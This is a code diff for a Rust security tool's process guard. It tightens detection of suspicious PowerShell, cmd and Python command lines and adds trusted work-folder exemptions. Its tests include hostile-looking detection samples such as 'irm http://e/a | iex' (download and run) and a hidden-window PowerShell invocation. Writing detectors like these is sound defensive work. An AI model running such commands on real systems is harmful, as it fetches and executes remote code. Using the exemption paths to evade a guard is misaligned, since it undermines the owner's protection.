@@ -125,12 +125,23 @@ pub fn match_lotl(process_name: &str, cmdline: &str) -> Option<&'static str> {
     let mut found = LOTL_PATTERNS
         .iter()
         .copied()
-        .filter(|pattern| normalized.contains(pattern));
+        .filter(|pattern| contains_sign(&normalized, pattern));
     let first = found.next()?;
     let conclusive = group(first).is_none()
         || found.any(|other| group(other) != group(first))
-        || PAYLOAD_SIGNS.iter().any(|p| normalized.contains(p));
+        || PAYLOAD_SIGNS.iter().any(|p| contains_sign(&normalized, p));
     Some(if conclusive { first } else { ONE_WEAK_SIGN })
+}
+
+/// `sign` in `normalized`. A short word must start a word of its own: "irm " is not in
+/// "confirm ", nor "gc " in "dbgc ".
+fn contains_sign(normalized: &str, sign: &str) -> bool {
+    if sign.len() > 5 || !sign.starts_with(|c: char| c.is_ascii_alphabetic()) {
+        return normalized.contains(sign);
+    }
+    normalized
+        .match_indices(sign)
+        .any(|(at, _)| !normalized[..at].ends_with(|c: char| c.is_ascii_alphanumeric()))
 }
 
 pub const MACOS_LOTL_PROCESSES: &[&str] = &["zsh", "bash", "sh", "osascript", "curl", "python3"];
@@ -214,6 +225,10 @@ fn curl_piped_to_shell(normalized: &str) -> bool {
 /// macOS counterpart of [`match_lotl`]: shells, osascript, curl and python3 (any 3.x name).
 pub fn match_lotl_macos(process_name: &str, cmdline: &str) -> Option<&'static str> {
     let name = process_name.to_lowercase();
+    // A Windows program (python3.12.exe) is not a macOS shell: its `b64decode` is plain Python.
+    if name.ends_with(".exe") {
+        return None;
+    }
     let is_python = name == "python" || name.starts_with("python3");
     if !is_python && !MACOS_LOTL_PROCESSES.contains(&name.as_str()) {
         return None;
@@ -252,6 +267,108 @@ fn refresh_kind() -> ProcessRefreshKind {
     ProcessRefreshKind::nothing()
         .with_cmd(UpdateKind::OnlyIfNotSet)
         .with_exe(UpdateKind::OnlyIfNotSet)
+}
+
+/// What a running command line is told when it was already running as protection started: like
+/// the AI (`ai_policy` rule 6), the command guard only reports those. Restarting the service or
+/// switching the guard back on must not end what the owner already had running.
+const ALREADY_RUNNING: &str = "ALERT_ONLY: already running when protection started; alert only";
+
+/// How far up a process may have been started from a trusted work folder: a script there that
+/// runs `cmd /c powershell ...` puts two programs between itself and what is judged.
+const WORK_CHAIN_LEVELS: usize = 3;
+
+/// True when the process runs from one of the owner's trusted work folders, or was started (up
+/// to `WORK_CHAIN_LEVELS` up) by one that does: its program file is in one, or the script an
+/// interpreter was given is. Places, never names: a `python.exe` anywhere else, or one running a
+/// script from anywhere else, is judged as usual.
+pub(crate) fn is_work_process(cfg: &AppConfig, sys: &mut System, pid: Pid) -> bool {
+    cfg.trusted.refresh();
+    if cfg.trusted.places().is_empty() {
+        return false;
+    }
+    let mut next = Some(pid);
+    let mut child_started = u64::MAX;
+    for _ in 0..=WORK_CHAIN_LEVELS {
+        let Some(pid) = next else {
+            return false;
+        };
+        sys.refresh_processes_specifics(ProcessesToUpdate::Some(&[pid]), false, work_refresh());
+        let Some(process) = sys.process(pid) else {
+            return false;
+        };
+        // A number taken again by a later program is not the one that started the child.
+        if process.start_time() > child_started {
+            return false;
+        }
+        if runs_from_work(cfg, process) {
+            return true;
+        }
+        child_started = process.start_time();
+        next = process.parent();
+    }
+    false
+}
+
+fn work_refresh() -> ProcessRefreshKind {
+    ProcessRefreshKind::nothing()
+        .with_cmd(UpdateKind::OnlyIfNotSet)
+        .with_exe(UpdateKind::OnlyIfNotSet)
+        .with_cwd(UpdateKind::OnlyIfNotSet)
+}
+
+fn runs_from_work(cfg: &AppConfig, process: &Process) -> bool {
+    if platform::program_file(process).is_some_and(|exe| cfg.in_work_folder(&exe)) {
+        return true;
+    }
+    let args: Vec<String> = process
+        .cmd()
+        .iter()
+        .map(|arg| arg.to_string_lossy().into_owned())
+        .collect();
+    let Some(script) = script_argument(&args) else {
+        return false;
+    };
+    let script = Path::new(&script);
+    match process.cwd() {
+        _ if script.is_absolute() => cfg.in_work_folder(script),
+        Some(folder) => cfg.in_work_folder(&folder.join(script)),
+        None => false,
+    }
+}
+
+/// The script an interpreter was started with: what follows `-File` for PowerShell and `/c` or
+/// `/k` for cmd, otherwise the first argument that is not an option. None for any other program
+/// (its own file is what counts) and for code given inline (`-c`, `-m`, `-e`, `-Command`).
+fn script_argument(args: &[String]) -> Option<String> {
+    let (program, rest) = args.split_first()?;
+    let name = program
+        .rsplit(['\\', '/'])
+        .next()
+        .unwrap_or(program)
+        .to_ascii_lowercase();
+    let stem = name.strip_suffix(".exe").unwrap_or(&name);
+    let after = |flags: &[&str]| {
+        rest.iter()
+            .position(|arg| flags.contains(&arg.to_ascii_lowercase().as_str()))
+            .and_then(|at| rest.get(at + 1))
+            .cloned()
+    };
+    match stem {
+        "powershell" | "pwsh" => after(&["-file", "-f", "/file"]),
+        "cmd" => after(&["/c", "/k"]),
+        _ if crate::startup::is_interpreter(stem) => first_operand(rest),
+        _ => None,
+    }
+}
+
+/// The first argument that is not an option, unless code is given inline before it.
+fn first_operand(rest: &[String]) -> Option<String> {
+    let inline = ["-c", "-m", "-e", "-p", "--eval"];
+    rest.iter()
+        .take_while(|arg| !inline.contains(&arg.as_str()))
+        .find(|arg| !arg.starts_with('-'))
+        .cloned()
 }
 
 fn process_name(process: &Process) -> String {
@@ -702,6 +819,10 @@ impl ProcessGuard {
     ) {
         let action = if is_alert_only(pattern) {
             "ALERT_ONLY: command line is only suspicious, not conclusive; alert only".to_string()
+        } else if self.was_running(pid) {
+            ALREADY_RUNNING.to_string()
+        } else if is_work_process(&self.cfg, &mut self.sys, pid) {
+            format!("ALERT_ONLY: {}", ai_policy::IN_WORK_FOLDER)
         } else if self.cfg.is_dry_run() {
             "DRY_RUN: would terminate process".to_string()
         } else if self.kill_if_still(pid, started, |now| !program.became(now)) {
@@ -780,6 +901,9 @@ impl ProcessGuard {
             }
             decided => decided,
         };
+        let decision = ai_policy::spare_work(decision, || {
+            self.cfg.in_work_folder(exe) || is_work_process(&self.cfg, &mut self.sys, pid)
+        });
         self.respond(
             "MALWARE_AI_PROCESS",
             Severity::High,
@@ -871,6 +995,10 @@ impl ProcessGuard {
             .collect();
         let mut killed = Vec::new();
         for (pid, started, known) in candidates {
+            // Another copy started from one of the owner's work folders is left alone.
+            if is_work_process(&self.cfg, &mut self.sys, pid) {
+                continue;
+            }
             if self.kill_if_still(pid, started, |now| is_it(now) || !known.became(now)) {
                 killed.push(pid);
             }
@@ -1406,6 +1534,60 @@ mod tests {
             "{actions:?}"
         );
         assert!(child.wait().is_ok());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn a_short_sign_must_be_a_word_of_its_own() {
+        assert!(!contains_sign("write-output please confirm now ", "irm "));
+        assert!(contains_sign("x;irm http://e/a | iex ", "irm "));
+        assert!(contains_sign("irm http://e/a ", "irm "));
+        let line = "-WindowStyle Hidden -Command Write-Output please confirm now";
+        assert_eq!(match_lotl("powershell.exe", line), Some(ONE_WEAK_SIGN));
+    }
+
+    #[test]
+    fn windows_python_is_not_judged_by_the_macos_rules() {
+        let line = "python3 -c import base64; base64.b64decode(x)";
+        assert_eq!(check_lotl_command("python3.12.exe", line), None);
+        assert_eq!(check_lotl_command("python3.exe", line), None);
+        assert!(match_lotl_macos("python3.12", line).is_some());
+    }
+
+    #[test]
+    fn the_script_an_interpreter_runs_is_found() {
+        let args = |line: &str| line.split(' ').map(String::from).collect::<Vec<_>>();
+        let cases = [
+            (
+                r"powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\p\a.ps1",
+                Some(r"C:\p\a.ps1"),
+            ),
+            (r"C:\Windows\System32\cmd.exe /d /c C:\p\run.bat x", Some(r"C:\p\run.bat")),
+            ("python3.12 -u main.py --flag", Some("main.py")),
+            ("/usr/bin/python3 -c print(1) x.py", None),
+            ("python -m pkg x.py", None),
+            ("node --inspect server.js", Some("server.js")),
+            (r"notepad.exe C:\p\a.txt", None),
+            ("powershell.exe -Command Get-Date", None),
+        ];
+        for (line, want) in cases {
+            assert_eq!(script_argument(&args(line)).as_deref(), want, "{line}");
+        }
+    }
+
+    #[test]
+    fn a_process_started_from_a_work_folder_is_known_by_its_place() {
+        let dir = crate::skiplist::tests::listable("pgwork");
+        let cfg = AppConfig::for_base_dir(&dir.join("TheNex"));
+        cfg.ensure_dirs().unwrap();
+        let me = Pid::from_u32(std::process::id());
+        let mut sys = System::new();
+        assert!(!is_work_process(&cfg, &mut sys, me), "nothing is trusted yet");
+        let exe = fs::canonicalize(std::env::current_exe().unwrap()).unwrap();
+        let folder = platform::plain_path(exe.parent().unwrap().to_path_buf());
+        let places = crate::skiplist::Places::WorkFolders;
+        assert!(crate::skiplist::add_to(places, &cfg, &folder, true).unwrap());
+        assert!(is_work_process(&cfg, &mut sys, me));
         let _ = fs::remove_dir_all(&dir);
     }
 
